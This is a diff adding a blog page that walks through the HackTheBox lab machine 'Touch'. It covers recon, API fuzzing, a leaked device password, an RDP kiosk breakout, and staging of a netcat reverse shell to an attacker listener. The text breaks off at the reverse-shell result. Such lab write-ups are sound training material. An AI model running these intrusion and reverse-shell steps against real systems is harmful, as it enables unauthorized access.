@@ -1,0 +1,1059 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="color-scheme" content="dark">
+    <meta name="theme-color" content="#0b1114">
+    <meta name="description" content="Full walkthrough of HTB&#39;s Touch (Easy, Windows): from a reused booking reference to API information disclosure, a kiosk-mode breakout over RDP, and privilege escalation to NT AUTHORITY&#92;SYSTEM via a MySQL UDF exploit.">
+    <!-- CSP via meta (GitHub Pages cannot send headers). No inline scripts/styles are used anywhere. -->
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com; font-src https://cdnjs.cloudflare.com; img-src 'self' data: https://www.hackthebox.com; connect-src 'none'; object-src 'none'; base-uri 'self'; form-action 'self'">
+    <meta name="google-site-verification" content="5OyKw1aUQ8X818R7vzp-ykhVG2Vx1iujYxZjFb8giOY" />
+    <title>HTB Season 12: Touch — Full Walkthrough - r3yshellz BLOG</title>
+    <link rel="icon" href="data:,">
+    <link rel="stylesheet" href="/css/style.css">
+    <!-- Icon font only (decorative icons are aria-hidden) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+    <script src="/js/script.js" defer></script>
+</head>
+<body class="writeup-page">
+    <a class="skip-link" href="#main">Skip to content</a>
+
+    <!-- SITE HEADER: sticky bar on mobile, fixed sidebar on desktop -->
+    <header class="site-header">
+        <a class="brand" href="/" aria-label="r3yshellz - go to homepage">
+            <img src="/img/profile.png" alt="" class="profile-pic" width="1024" height="1024" decoding="async">
+            <span class="brand-text">
+                <span class="nickname">r3yshellz</span>
+                <span class="motto">"Hunt Logic, Not Luck"</span>
+            </span>
+        </a>
+
+        <nav class="primary-nav" aria-label="Primary">
+            <a href="/" class="nav-link"><i class="fa-solid fa-house" aria-hidden="true"></i> <span>HOMEPAGE</span></a>
+            <a href="/writeups" class="nav-link" aria-current="page"><i class="fas fa-folder-open" aria-hidden="true"></i> <span>WRITEUPS</span></a>
+            <a href="/profile" class="nav-link"><i class="fas fa-user-shield" aria-hidden="true"></i> <span>PROFILE</span></a>
+        </nav>
+
+        <nav class="social-icons" aria-label="Social links">
+            <a href="https://github.com/reyluchaabiell" target="_blank" rel="noopener noreferrer" aria-label="GitHub (opens in new tab)"><i class="fab fa-github" aria-hidden="true"></i></a>
+            <a href="https://www.linkedin.com/in/reylucha-biel/" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn (opens in new tab)"><i class="fab fa-linkedin" aria-hidden="true"></i></a>
+            <a href="https://www.instagram.com/reylucha_biel/" target="_blank" rel="noopener noreferrer" aria-label="Instagram (opens in new tab)"><i class="fab fa-instagram" aria-hidden="true"></i></a>
+            <a href="mailto:biellreyluchaa@gmail.com" aria-label="Send email"><i class="fas fa-envelope" aria-hidden="true"></i></a>
+        </nav>
+    </header>
+
+    <div class="page">
+        <main id="main" tabindex="-1">
+            <div class="content-inner">
+                <header class="writeup-hero">
+    <div class="hero-main">
+        <div class="hero-meta">
+            <span class="category-badge">BOOT2ROOT</span>
+            <span class="date-text"><i class="fas fa-calendar-alt" aria-hidden="true"></i> <time datetime="2026-11-28">28 Nov 2026</time></span>
+        </div>
+        <h1 class="hero-title glitch">HTB Season 12: Touch — Full Walkthrough</h1>
+        
+        <ul class="tag-list" aria-label="Tags">
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> htb</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> boot2root</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> windows</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> api</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> udf</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> mysql</li>
+            
+        </ul>
+        
+    </div>
+
+    
+    <div class="hero-icon-wrap">
+        <img src="/img/touch/Touch.webp" alt="" class="writeup-header-icon" width="120" height="120" decoding="async">
+    </div>
+    
+</header>
+
+
+<aside class="tldr-box" aria-labelledby="tldr-title">
+    <h2 id="tldr-title"><i class="fas fa-bolt" aria-hidden="true"></i> TL;DR (Executive Summary)</h2>
+    <p>A booking reference reused from the previous machine unlocks a kiosk device dashboard, leaking local credentials that lead to an RDP kiosk breakout, a stabilized reverse shell, and full SYSTEM access through a classic MySQL UDF privilege escalation.</p>
+</aside>
+
+
+<article class="writeup-content prose">
+    <table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Author</strong></td>
+<td>r3yshellz</td>
+</tr>
+<tr>
+<td><strong>Platform / Difficulty</strong></td>
+<td>HackTheBox Machine — Easy (585 xp) — Windows</td>
+</tr>
+<tr>
+<td><strong>Machine Author</strong></td>
+<td>TheCyberGeek</td>
+</tr>
+<tr>
+<td><strong>Core Techniques</strong></td>
+<td>Credential reuse, unauthenticated API information disclosure, kiosk-mode breakout, MySQL UDF privilege escalation</td>
+</tr>
+</tbody>
+</table>
+<h3>Attack Chain Overview</h3>
+<pre><code class="language-mermaid">graph LR
+A[Nmap Recon] --&gt; B[Web &amp; API Enumeration :8443]
+B --&gt; C[&quot;/api/status leaks device serial&quot;]
+C --&gt; D[DeviceHub Dashboard: KioskUser creds leaked]
+D --&gt; E[RDP as KioskUser]
+E --&gt; F[Kiosk Breakout to cmd.exe]
+F --&gt; G[Netcat Reverse Shell]
+G --&gt; H[user.txt]
+H --&gt; I[ProgramData: plaintext MySQL root pw]
+I --&gt; J[Malicious UDF DLL via SMB]
+J --&gt; K[&quot;sys_exec() as NT AUTHORITY\SYSTEM&quot;]
+K --&gt; L[root.txt]
+</code></pre>
+<h3><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h12M4 18h16"/></svg> Simple Explanation</h3>
+<p>Touch plays like an airport kiosk that trusts you a little too much. A name and booking code borrowed from a previous challenge get you into a web dashboard that happily hands back device login credentials in plain sight. From there, a kiosk screen that's supposed to keep you locked inside a scanner app lets you pop out into a full desktop with nothing more than a well-timed error pop-up. And once you're on the box, the database root password is just sitting in a batch script — the kind of oversight that turns a routine MySQL login into a one-way ticket to <code>NT AUTHORITY\SYSTEM</code>.</p>
+<hr>
+<h2>1. Challenge Description</h2>
+<p><strong>Machine Information</strong></p>
+<p>In the Layover machine, you uncovered a name and a booking confirmation code. Maybe they'll come in handy here? <code>Jenny Crawford</code> / <code>KS7X2M</code></p>
+<p><strong>Initial access info:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Target</td>
+<td><code>10.129.5.137</code> (Touch, HTB)</td>
+</tr>
+<tr>
+<td>Initial Information</td>
+<td><code>Jenny Crawford</code> / <code>KS7X2M</code></td>
+</tr>
+<tr>
+<td>Note</td>
+<td>No challenge files were provided — just the credentials above, typical of a real-world pentest simulation</td>
+</tr>
+</tbody>
+</table>
+<h2>2. Concepts You Need to Understand</h2>
+<ul>
+<li><strong>API Information Disclosure:</strong> When an endpoint returns more than it should to an unauthenticated (or under-authenticated) caller — in this case, a &quot;just checking device status&quot; route that quietly leaks a serial number used elsewhere as a login secret.</li>
+<li><strong>Kiosk Mode / Kiosk Breakout:</strong> Kiosk mode locks an application into a single full-screen window so the end user can't reach the underlying desktop. It's only as strong as its error handling — an unhandled exception or a stray clickable URL in a pop-up is often enough to pop out into the OS.</li>
+<li><strong>Living-off-the-Land Binaries (LOLBins):</strong> Using tools that already ship with Windows (here, <code>certutil</code>) to pull down attacker-controlled files instead of bringing in extra tooling that might get flagged.</li>
+<li><strong>MySQL UDF (User Defined Functions) Exploitation:</strong> A technique that abuses MySQL's &quot;bring your own function&quot; feature to run operating-system commands. In short: MySQL lets you register a compiled library (<code>.so</code> on Linux, <code>.dll</code> on Windows) containing a custom function, and then runs that function with the privileges of the account the MySQL process runs as — often a highly privileged one. Pull it off, and &quot;I have database access&quot; becomes &quot;I have OS-level code execution.&quot;</li>
+</ul>
+<h2>3. Reconstructing the Thought Process (Recon &amp; Analysis)</h2>
+<p><strong>What I noticed first:</strong> A small set of open ports, one of which (<code>8443</code>) turned out to be hosting a custom, branded web application instead of a generic IIS/HTTPAPI placeholder page.
+<strong>Initial hypothesis:</strong> That custom app on <code>8443</code> is almost certainly the intended attack surface, and the leftover creds from Layover are meant to be used <em>somewhere</em> in this chain — just maybe not where I'd expect.
+<strong>Why that hypothesis made sense:</strong> A Windows box with RPC/RDP/WinRM open but no obvious web app on the standard ports usually means the &quot;real&quot; entry point is hiding on a non-standard port — and <code>8443</code> delivering a login page for something called &quot;Nexion DeviceHub&quot; was exactly that signal.</p>
+<h4>Step 1 — RECONNAISSANCE</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Map out the network layout on the target</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ sudo nmap -sCV &lt;TARGET-IP&gt;
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">Starting Nmap 7.99 ( https://nmap.org ) at 2026-11-30 07:32 +0000
+Nmap scan report for 10.129.5.137 (10.129.5.137)
+Host is up (0.24s latency).
+Not shown: 996 filtered tcp ports (no-response)
+PORT     STATE SERVICE       VERSION
+135/tcp  open  msrpc         Microsoft Windows RPC
+3389/tcp open  ms-wbt-server Microsoft Terminal Service
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+8443/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-trane-info: Problem with XML parsing of /evox/about
+|_http-server-header: Microsoft-HTTPAPI/2.0
+| http-title: Nexion DeviceHub - Login
+|_Requested resource was /login
+|_http-cors: GET POST PUT OPTIONS
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 106.83 seconds
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>Four ports stood out: <code>135/tcp</code> (MSRPC), <code>3389/tcp</code> (RDP), <code>5985/tcp</code> (WinRM), and <code>8443/tcp</code> (a custom HTTPAPI service). Here's how I read each one:</p>
+<ul>
+<li><strong>135/tcp — MSRPC (Microsoft Windows RPC):</strong> The standard Windows RPC endpoint. Useful for enumeration (<code>rpcclient</code>, <code>enum4linux</code>) but rarely a direct entry point on its own — mainly confirms this is a Windows host and can occasionally leak user/share info.</li>
+<li><strong>3389/tcp — MS-WBT-Server (RDP):</strong> Remote Desktop. High value once valid credentials are in hand from another foothold, as it opens up GUI/lateral access — but useless without creds, so just noted for later.</li>
+<li><strong>5985/tcp — WinRM (Microsoft HTTPAPI httpd 2.0):</strong> WinRM over HTTP on its default port. High value if credentials (user + password/hash) turn up — <code>evil-winrm</code> is a one-liner away from a shell. A very common primary target on HTB Windows boxes. The <code>Not Found</code> title is expected; this isn't meant to be browsed like a website.</li>
+<li><strong>8443/tcp — Microsoft HTTPAPI httpd 2.0:</strong> The most interesting one. The title reads <code>Nexion DeviceHub - Login</code> and redirects to <code>/login</code>. The <code>http-cors</code> header (<code>GET POST PUT OPTIONS</code>) hints at API/CORS handling, and the <code>http-trane-info</code> XML parsing error on <code>/evox/about</code> is a classic fingerprint of Trane/Nexion building-management (HVAC-style) device firmware. This looks like a custom web application — most likely the primary attack surface (login page, API, possible auth bypass or default creds).</li>
+</ul>
+<h4>Step 2 — Website Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find hidden data that's useful for escalation</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<p><img src="/img/touch/step1.webp" alt="Nexion DeviceHub login page on port 8443"></p>
+<ul>
+<li>Accessing the website interface on <code>:8443</code>, we land on a login page — but trying the initial access info we already have (<code>Jenny Crawford</code> / <code>KS7X2M</code>) here is a dead end, it simply doesn't apply.</li>
+</ul>
+<blockquote>
+<p>Inspect a source code</p>
+</blockquote>
+<pre><code class="language-bash">$ curl -si http://&lt;TARGET-IP&gt;:8443/login
+</code></pre>
+<ul>
+<li>Digging through the page source for anything hidden.</li>
+</ul>
+<blockquote>
+<p>Do a directory enumeration using feroxbuster, to find hidden endpoints that might reveal more</p>
+</blockquote>
+<pre><code class="language-bash">$ feroxbuster -u http://&lt;TARGET-IP&gt;:8443 -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt 
+</code></pre>
+<ul>
+<li>Looking for hidden directories that might matter for the next stage.</li>
+</ul>
+<blockquote>
+<p>Digging deeper into the /api endpoint</p>
+</blockquote>
+<pre><code class="language-bash">$ ffuf -u http://&lt;TARGET-IP&gt;:8443/api/FUZZ \
+-w /usr/share/seclists/Discovery/Web-Content/common.txt \
+-mc 200,204,301,307,401,403 \
+-fc 302
+</code></pre>
+<ul>
+<li>Using ffuf for a faster, non-recursive pass.</li>
+</ul>
+<pre><code class="language-bash">$ curl -si http://&lt;TARGET-IP&gt;:8443/api/status
+</code></pre>
+<ul>
+<li>Let's hit it and see what comes back!</li>
+<li>Accessing the Nexion DeviceHub dashboard using the serial number we just found.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">HTTP/1.1 200 OK
+Transfer-Encoding: chunked
+Content-Type: text/html; charset=utf-8
+Server: Microsoft-HTTPAPI/2.0
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, PUT, OPTIONS
+Access-Control-Allow-Headers: Content-Type
+Date: Mon, 30 Nov 2026 15:09:41 GMT
+
+&lt;!DOCTYPE html&gt;&lt;html lang=&quot;en&quot;&gt;&lt;head&gt;&lt;meta charset=&quot;UTF-8&quot;&gt;&lt;title&gt;Nexion DeviceHub - Login&lt;/title&gt;&lt;link rel=&quot;icon&quot; href=&quot;/favicon.svg&quot; type=&quot;image/svg+xml&quot;&gt;&lt;link rel=&quot;stylesheet&quot; href=&quot;/css/style.css&quot;&gt;
+&lt;style&gt;body{display:flex;align-items:center;justify-content:center;min-height:100vh}.login-box{width:380px;background:#161a23;border:1px solid #2a2e38;border-radius:12px;padding:40px}.login-logo{width:48px;height:48px;background:#2563eb;border-radius:10px;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:24px;color:#fff;margin:0 auto 20px}.login-title{text-align:center;font-size:18px;font-weight:700;color:#e0e0e0;margin-bottom:4px}.login-sub{text-align:center;font-size:12px;color:#666;margin-bottom:28px}.login-input{width:100%;padding:12px 14px;background:#0f1117;border:1px solid #2a2e38;border-radius:6px;color:#e0e0e0;font-size:14px;margin-bottom:16px}.login-input:focus{border-color:#2563eb;outline:none}.login-input::placeholder{color:#555}.login-btn{width:100%;padding:12px;background:#2563eb;color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:600;cursor:pointer}.login-btn:hover{background:#1d4ed8}.login-error{background:#3b1c1c;border:1px solid #7f1d1d;color:#f87171;padding:10px 14px;border-radius:6px;font-size:12px;margin-bottom:16px;text-align:center}.login-hint{text-align:center;font-size:11px;color:#444;margin-top:20px;cursor:help}&lt;/style&gt;
+&lt;/head&gt;&lt;body&gt;&lt;div class=&quot;login-box&quot;&gt;&lt;div class=&quot;login-logo&quot;&gt;&lt;svg viewBox=&quot;0 0 36 36&quot; width=&quot;28&quot; height=&quot;28&quot; fill=&quot;none&quot; xmlns=&quot;http://www.w3.org/2000/svg&quot;&gt;&lt;rect x=&quot;2&quot; y=&quot;4&quot; width=&quot;32&quot; height=&quot;28&quot; rx=&quot;3&quot; stroke=&quot;#fff&quot; stroke-width=&quot;2.5&quot;/&gt;&lt;path d=&quot;M8 14h20M8 20h20M8 26h12&quot; stroke=&quot;#60a5fa&quot; stroke-width=&quot;2&quot; stroke-linecap=&quot;round&quot;/&gt;&lt;rect x=&quot;10&quot; y=&quot;1&quot; width=&quot;16&quot; height=&quot;6&quot; rx=&quot;2&quot; fill=&quot;#2563eb&quot; stroke=&quot;#fff&quot; stroke-width=&quot;1.5&quot;/&gt;&lt;circle cx=&quot;18&quot; cy=&quot;4&quot; r=&quot;1.5&quot; fill=&quot;#fff&quot;/&gt;&lt;/svg&gt;&lt;/div&gt;&lt;div class=&quot;login-title&quot;&gt;Nexion DocReader&lt;/div&gt;&lt;div class=&quot;login-sub&quot;&gt;DeviceHub DH-100 — Gate B7&lt;/div&gt;&lt;form method=&quot;POST&quot; action=&quot;/login&quot;&gt;&lt;input type=&quot;password&quot; name=&quot;password&quot; class=&quot;login-input&quot; placeholder=&quot;Device password&quot; autofocus required&gt;&lt;button type=&quot;submit&quot; class=&quot;login-btn&quot;&gt;Sign In&lt;/button&gt;&lt;/form&gt;&lt;div style=&quot;margin-top:16px;padding-top:16px;border-top:1px solid #2a2e38;text-align:center&quot;&gt;&lt;div style=&quot;font-size:10px;color:#555;letter-spacing:1px;margin-bottom:10px&quot;&gt;STAFF ACCESS&lt;/div&gt;&lt;button onclick=&quot;scanBadge()&quot; id=&quot;badgeBtn&quot; style=&quot;width:100%;padding:10px;background:#1a1e28;color:#888;border:1px solid #2a2e38;border-radius:6px;font-size:12px;cursor:pointer;font-family:monospace&quot;&gt;Scan Staff Badge&lt;/button&gt;&lt;div id=&quot;badgeStatus&quot; style=&quot;font-size:11px;color:#555;margin-top:8px&quot;&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class=&quot;login-hint&quot; title=&quot;The default password is the device serial number included in your DeviceHub packaging.&quot;&gt;Forgot your password?&lt;/div&gt;&lt;/div&gt;&lt;script&gt;function scanBadge(){var btn=document.getElementById('badgeBtn');var st=document.getElementById('badgeStatus');btn.disabled=true;btn.textContent='Scanning...';st.textContent='Place badge on scanner...';st.style.color='#0ea5e9';fetch('/login/badge',{method:'POST'}).then(r=&gt;r.json()).then(d=&gt;{if(d.success){st.textContent='Badge verified: '+d.name;st.style.color='#4ade80';setTimeout(()=&gt;window.location.href=d.redirect,1000)}else{st.textContent=d.error||'Badge scan failed';st.style.color='#f87171';btn.disabled=false;btn.textContent='Scan Staff Badge'}}).catch(()=&gt;{st.textContent='Scanner unavailable';st.style.color='#f87171';btn.disabled=false;btn.textContent='Scan Staff Badge'})}&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;
+</code></pre>
+<pre><code class="language-html">&lt;div class=&quot;login-hint&quot; title=&quot;The default password is the device serial number included in your DeviceHub packaging.&quot;&gt;Forgot your password?&lt;/div&gt;
+</code></pre>
+<ul>
+<li>This result hints that something else is hiding, waiting to be found — the login page itself tells us the default password <em>is</em> the device serial number.</li>
+</ul>
+<pre><code class="language-bash"> ___  ___  __   __     __      __         __   ___
+|__  |__  |__) |__) | /  `    /  \ \_/ | |  \ |__
+|    |___ |  \ |  \ | \__,    \__/ / \ | |__/ |___
+by Ben &quot;epi&quot; Risher 🤓                 ver: 2.13.1
+───────────────────────────┬──────────────────────
+ 🎯  Target Url            │ http://10.129.5.137:8443/
+ 🚩  In-Scope Url          │ 10.129.5.137
+ 🚀  Threads               │ 50
+ 📖  Wordlist              │ /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt
+ 👌  Status Codes          │ All Status Codes!
+ 💥  Timeout (secs)        │ 7
+ 🦡  User-Agent            │ feroxbuster/2.13.1
+ 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+ 🔎  Extract Links         │ true
+ 🏁  HTTP methods          │ [GET]
+ 🔃  Recursion Depth       │ 4
+ 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+───────────────────────────┴──────────────────────
+ 🏁  Press [ENTER] to use the Scan Management Menu™
+──────────────────────────────────────────────────
+302      GET        0l        0w        0c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+403      GET        1l        2w       35c http://10.129.5.137:8443/api
+200      GET        1l       37w      452c http://10.129.5.137:8443/favicon.ico
+200      GET        1l       37w      452c http://10.129.5.137:8443/favicon.svg
+200      GET        3l      124w     3572c http://10.129.5.137:8443/login
+200      GET        1l       40w     3494c http://10.129.5.137:8443/css/style.css
+200      GET        3l      124w     3572c http://10.129.5.137:8443/login/
+[####################] - 41s     9514/9514    0s      found:6       errors:0      
+[####################] - 27s     4751/4751    178/s   http://10.129.5.137:8443/ 
+[####################] - 25s     4751/4751    191/s   http://10.129.5.137:8443/login/
+</code></pre>
+<ul>
+<li>The most interesting find here is the <code>/api</code> endpoint — it clearly exists, but checking it returns a <code>403</code> with <code>{&quot;error&quot;:&quot;Authentication required&quot;}</code>. So it's there but gated, which means it's worth enumerating further.</li>
+</ul>
+<pre><code class="language-bash">
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.129.5.137:8443/api/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,204,301,307,401,403
+ :: Filter           : Response status: 302
+________________________________________________
+
+status                  [Status: 200, Size: 116, Words: 3, Lines: 1, Duration: 234ms]
+:: Progress: [4750/4750] :: Job [1/1] :: 170 req/sec :: Duration: [0:00:29] :: Errors: 0 ::
+</code></pre>
+<ul>
+<li>Only one new endpoint turned up: <code>/api/status</code>. Looks promising — let's check it.</li>
+</ul>
+<pre><code class="language-bash">HTTP/1.1 200 OK
+Transfer-Encoding: chunked
+Content-Type: application/json
+Server: Microsoft-HTTPAPI/2.0
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, PUT, OPTIONS
+Access-Control-Allow-Headers: Content-Type
+Date: Mon, 30 Nov 2026 15:46:45 GMT
+
+{&quot;device&quot;:&quot;Nexion DeviceHub DH-100&quot;,&quot;serial&quot;:&quot;&lt;redacted&gt;&quot;,&quot;firmware&quot;:&quot;1.4.2&quot;,&quot;status&quot;:&quot;online&quot;,&quot;uptime&quot;:56805}  
+</code></pre>
+<ul>
+<li>We found the serial number mentioned earlier on the login page!</li>
+</ul>
+<p><img src="/img/touch/step2.webp" alt="Nexion DeviceHub dashboard — connected printer &amp; scanner devices"></p>
+<pre><code class="language-text">Passport Scanner — Nexion DocReader SR-4200
+Serial	NX-SR-2024-0042
+Firmware	4.2.1
+Connection	USB 3.0
+Status	offline
+Username	•••••••• show
+Password	•••••••• show
+</code></pre>
+<pre><code class="language-text">Boarding Pass Printer — Nexion TP-820
+Serial	NX-TP-2024-0042
+Firmware	2.8.3
+Connection	USB 2.0
+Status	offline
+Username	•••••••• show
+Password	•••••••• show
+</code></pre>
+<ul>
+<li>Once inside, the dashboard shows two connected devices — a printer and a scanner — and right there it leaks a <code>KioskUser:&lt;redacted&gt;</code> credential.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>The login page's weak default — the device serial number baked right into the page source — is the root of this chain. Directory enumeration surfaces the <code>/api</code> endpoint and its <code>/api/status</code> sub-path, which discloses that exact serial number. Using it to log in opens the device dashboard, which in turn leaks a fresh <code>KioskUser</code> credential for the next stage.</p>
+<h4>Step 3 — RDP Access as KioskUser</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find out what's possible once we're inside this RDP session</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ xfreerdp /v:&lt;TARGET-IP&gt; /u:KioskUser /p:'&lt;redacted&gt;' /sec:rdp /cert:ignore +clipboard /dynamic-resolution
+</code></pre>
+<ul>
+<li>Connecting over RDP, since the initial network enumeration already confirmed the RDP port was open and reachable.</li>
+</ul>
+<blockquote>
+<p>Looking for a way to escape the kiosk view and reach a cmd shell</p>
+</blockquote>
+<ul>
+<li>Remember the two devices we saw powered on in the Nexion DeviceHub dashboard earlier? Try hitting Power Off on both.</li>
+<li>Follow the kiosk flow until the LOOKUP screen, then fill in BOOKING REF and LAST NAME with the initial info we have — <code>KS7X2M</code> / <code>CRAWFORD</code> — and click FIND BOOKING.</li>
+<li>With both devices powered off, clicking FIND BOOKING triggers an error pop-up. Click the URL that appears inside that pop-up, and we break out of the scanner kiosk view. To actually reach <code>cmd.exe</code> from there, use the <code>CTRL+O</code> shortcut.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong>
+<img src="/img/touch/step3.webp" alt="RDP session landing on the Nexion kiosk scanner interface"></p>
+<ul>
+<li>Confirms the RDP session lands us straight on the kiosk scanner screen.</li>
+</ul>
+<p><img src="/img/touch/step4.webp" alt="Filling the lookup form with booking reference and last name">
+<img src="/img/touch/step5.webp" alt="Triggering the error pop-up after powering off both devices">
+<img src="/img/touch/step6.webp" alt="Error pop-up with the clickable URL that breaks out of the kiosk"></p>
+<ul>
+<li>Filling in the lookup form to trigger the error that lets us escape.</li>
+</ul>
+<p><img src="/img/touch/step7.webp" alt="Kiosk view broken out into the underlying desktop">
+<img src="/img/touch/step8.webp" alt="cmd.exe reached via CTRL+O"></p>
+<ul>
+<li>Landed on <code>cmd.exe</code> at <code>C:\Windows\System32\cmd.exe</code>.</li>
+<li>Heads up: this cmd shell is painful to work with — copy-pasting commands is a nightmare — so I decided to pop a reverse shell instead.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>RDP access with the <code>KioskUser</code> credential drops us straight into the scanner kiosk app. Powering off both devices from the dashboard and then triggering a lookup with our known booking info forces an error pop-up — and that pop-up is the crack that lets us escape the locked-down kiosk view.</p>
+<h4>Step 4 — Getting a Stable Shell Using a Reverse Shell</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Get a shell comfortable enough to run commands and copy-paste freely</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Prep on the attacker box (Kali Linux)</p>
+</blockquote>
+<pre><code class="language-bash">$ ip -4 addr show tun0 | grep inet
+$ export ATTACKER_IP=&lt;ATTACKER-IP&gt;
+$ locate nc.exe | grep windows-resources
+$ cp /usr/share/windows-resources/binaries/nc.exe .
+$ sudo python3 -m http.server 80 
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+</code></pre>
+<ul>
+<li>Staging the netcat binary to push over to the kiosk target.</li>
+</ul>
+<pre><code class="language-bash">nc -lvnp 4444
+listening on [any] 4444 ...
+</code></pre>
+<ul>
+<li>Spinning up a listener to catch the callback.</li>
+</ul>
+<blockquote>
+<p>From the Windows RDP cmd.exe, grab the netcat binary with Windows' built-in certutil tool and fire it off to the listener on the attacker box
+<img src="/img/touch/step9.webp" alt="Fetching nc.exe on the target via certutil">
+<img src="/img/touch/step10.webp" alt="Launching nc.exe to call back to the attacker listener"></p>
+</blockquote>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
